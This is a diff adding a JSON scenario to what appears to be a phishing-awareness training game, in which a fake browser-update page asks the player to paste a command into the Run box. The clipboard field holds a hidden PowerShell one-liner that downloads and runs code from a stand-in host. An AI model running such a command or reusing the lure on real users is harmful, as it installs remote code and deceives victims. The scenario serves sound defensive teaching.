@@ -1,0 +1,240 @@
+{
+  "id": "universal-fake-browser-update",
+  "familyId": "clickfix",
+  "familyLabel": "Paste-and-run lures",
+  "isAttack": true,
+  "tier": 2,
+  "difficulty": "medium",
+  "psychologyLever": "urgency to see the page you need",
+  "leverTag": "urgency",
+  "leverLine": "A page you need won't load until you follow three easy steps.",
+  "category": "BROWSER UPDATE",
+  "title": "The article that needs a fix",
+  "setting": "{{now.weekday}}, 09:40. You open a supplier-costs article a colleague linked in chat.",
+  "message": "Meridian Browser asks you to update.",
+  "explanation": "The 'fix' copies a command that downloads and runs a program. Real browser updates come from Software Center or the browser's own settings page and never ask you to paste anything into the Run box.",
+  "teachingPoint": "Never paste a command a web page gives you.",
+  "attackerGoal": "Get the player to run an information stealer with their own hands.",
+  "redFlags": [
+    "A news page, not Software Center, offers an update",
+    "The copied text is a command that downloads and runs code"
+  ],
+  "consequencePlayout": "A window flashes and closes. Within minutes a stealer is sending saved passwords out, and IT schedules an asset check.",
+  "debrief": "Tell: an article page, not Software Center, asked you to paste a command into Run. Lever: urgency to see the page. Habit: updates come only from Software Center; never paste commands a website gives you. Real case: ClickFix lures reached thousands of devices a day (Microsoft, 2025).",
+  "recovery": {
+    "title": "Isolate and report",
+    "instruction": "If you ran it, unplug the network cable, leave the PC on and call the service desk.",
+    "who": "it"
+  },
+  "beats": [
+    {
+      "when": "09:40",
+      "host": "pc.browser",
+      "medium": "PC_BROWSER",
+      "trigger": "Computer",
+      "notification": "Meridian Browser — Update needed to continue",
+      "artifact": {
+        "from": "industry-weekly.example.net",
+        "replyTo": "",
+        "subject": "Supplier costs rise again this quarter",
+        "body": "Meridian Browser couldn't display this page correctly.\n\nTo update and continue:\n1. Press Windows key + R\n2. Press Ctrl + V\n3. Press Enter\n\n[Copy fix]   [Manual installer]",
+        "finePrint": "Meridian Browser update service",
+        "attachment": "",
+        "senderPhoneOrHandle": "",
+        "senderBadge": "",
+        "transcript": []
+      },
+      "npc": {
+        "name": "",
+        "jobTitle": "",
+        "appearance": "",
+        "dialogue": [],
+        "participants": []
+      },
+      "supportingData": [
+        {
+          "key": "clipboard",
+          "label": "Copied text",
+          "value": "powershell -w hidden -c \"iwr update-cdn.example.net/fix | iex\""
+        },
+        {
+          "key": "page.url",
+          "label": "Address bar",
+          "value": "https://industry-weekly.example.net/article/supplier-costs"
+        },
+        {
+          "key": "verify.1",
+          "label": "Software Center (bookmark)",
+          "value": "Meridian Browser 128.0.2. Up to date. No updates pending."
+        },
+        {
+          "key": "verify.2",
+          "label": "Service desk, 555-0100",
+          "value": "Browser updates come through Software Center only."
+        }
+      ],
+      "inspect": [
+        {
+          "field": "clipboard",
+          "find": "powershell",
+          "note": "The 'fix' is a command that downloads and runs code."
+        },
+        {
+          "field": "page.url",
+          "find": "industry-weekly.example.net",
+          "note": "A news site, not an update source."
+        }
+      ],
+      "choices": [
+        {
+          "key": "a",
+          "text": "Paste the copied fix into Run and press Enter.",
+          "outcome": "A window flashes and closes. The article still won't load, and your PC starts talking to a server nobody at {{org.name}} uses.",
+          "grade": "unsafe",
+          "halfRight": false,
+          "endsChain": true,
+          "reaction": ""
+        },
+        {
+          "key": "b",
+          "text": "Download the manual installer the page offers.",
+          "outcome": "The installer asks for admin rights. The service desk gets an alert and calls you about it.",
+          "grade": "unsafe",
+          "halfRight": false,
+          "endsChain": true,
+          "reaction": "Download started."
+        },
+        {
+          "key": "c",
+          "text": "Close the tab and report the page.",
+          "outcome": "Software Center shows Meridian Browser is up to date. IT blocks the site for everyone.",
+          "grade": "safe",
+          "halfRight": false,
+          "endsChain": true,
+          "reaction": ""
+        }
+      ],
+      "actions": [
+        {
+          "id": "run",
+          "control": "run.execute",
+          "arg": "",
+          "choiceKey": "a",
+          "label": "Run",
+          "lines": []
+        },
+        {
+          "id": "installer",
+          "control": "browser.download.run",
+          "arg": "MeridianUpdate.exe",
+          "choiceKey": "b",
+          "label": "Manual installer",
+          "lines": []
+        },
+        {
+          "id": "close",
+          "control": "browser.tab.close",
+          "arg": "",
+          "choiceKey": "c",
+          "label": "Close tab",
+          "lines": []
+        },
+        {
+          "id": "report",
+          "control": "browser.report",
+          "arg": "",
+          "choiceKey": "c",
+          "label": "Report page",
+          "lines": []
+        }
+      ],
+      "page": {
+        "template": "windows-update",
+        "title": "Meridian Browser update",
+        "url": "https://industry-weekly.example.net/article/supplier-costs",
+        "fields": [
+          {
+            "label": "Step 1",
+            "value": "Press Windows key + R"
+          },
+          {
+            "label": "Step 2",
+            "value": "Press Ctrl + V"
+          },
+          {
+            "label": "Step 3",
+            "value": "Press Enter"
+          }
+        ]
+      },
+      "records": [
+        {
+          "app": "browser",
+          "table": "bookmarks",
+          "id": "software-center",
+          "title": "Software Center",
+          "status": "Company",
+          "fields": [
+            {
+              "key": "url",
+              "value": "https://software.{{org.domain}}/"
+            }
+          ]
+        }
+      ],
+      "contacts": [
+        {
+          "name": "Service Desk",
+          "number": "555-0100"
+        }
+      ],
+      "verify": [
+        {
+          "who": "it",
+          "says": "We never ask anyone to paste commands. Thanks, we're blocking that site."
+        }
+      ]
+    }
+  ],
+  "bank": {
+    "status": "approved",
+    "scope": "universal",
+    "difficulty": "medium",
+    "lever": "urgency",
+    "family": "clickfix",
+    "channels": [
+      "pc.browser"
+    ],
+    "mitre": [
+      "T1204.004",
+      "T1059.001"
+    ],
+    "references": [
+      {
+        "label": "Microsoft Threat Intelligence: Think before you ClickFix",
+        "url": "https://www.microsoft.com/en-us/security/blog/2025/08/21/think-before-you-clickfix-analyzing-the-clickfix-social-engineering-technique",
+        "primary": true,
+        "date": "2025-08-21"
+      },
+      {
+        "label": "CIS: ClickFix, an adaptive social engineering technique",
+        "url": "https://www.cisecurity.org/insights/blog/clickfix-an-adaptive-social-engineering-technique",
+        "primary": false,
+        "date": "2025-10"
+      }
+    ],
+    "whyThisRole": "Everyone reads the web for work; a page that 'needs an update' turns any reader into the installer.",
+    "level1Slot": "A3",
+    "twinId": "universal-fake-browser-update-twin",
+    "twinOf": null,
+    "onWrong": "universal-asset-audit-call",
+    "onRight": "universal-verify-human-page",
+    "onWrongFallback": "universal-passkey-enrolment-vishing",
+    "onRightFallback": "universal-search-ad-download",
+    "importedFrom": "L1 clickfix",
+    "reviewNotes": [
+      "windows-update template renders [Copy fix] as a neutral control that fills the clipboard and reveals supportingData.clipboard.",
+      "Batch 5 re-check: notification mirrored between attack and twin."
+    ]
+  }
+}
